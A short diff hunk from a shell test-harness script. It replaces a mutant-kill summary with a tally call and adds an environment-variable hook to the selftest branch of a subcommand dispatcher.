-    printf -- '--- %s/%s mutants killed ---\n' "$pass" "$((pass + fail))"
-    [ "$fail" -eq 0 ]
+    wait
+    mutant_tally "$tmp/ans" "${names[@]}"
 }
 
 case "${1:-}" in
     --run) shift; run_night "$@" ;;
     --judge) [ -n "${2:-}" ] || die3 "--judge DIR"; judge "$2" ;;
     --classify) [ $# -ge 3 ] || die3 "--classify TOOL CWD [ARG...]"; t=$2; d=$3; shift 3; wg_classify "$t" "${WG_STATE:-/nonexistent-state}" "$d" "$@" ;;
-    --selftest) selftest ;;
+    --selftest) [ -z "${REHEARSE_FIRST_BROKE:-}" ] || first_broke_ends; selftest ;;
     --streak) shift; streak "$@" ;;
     --pick-c) shift; pick_c "$@" ;;
     --mutants) mutants ;;
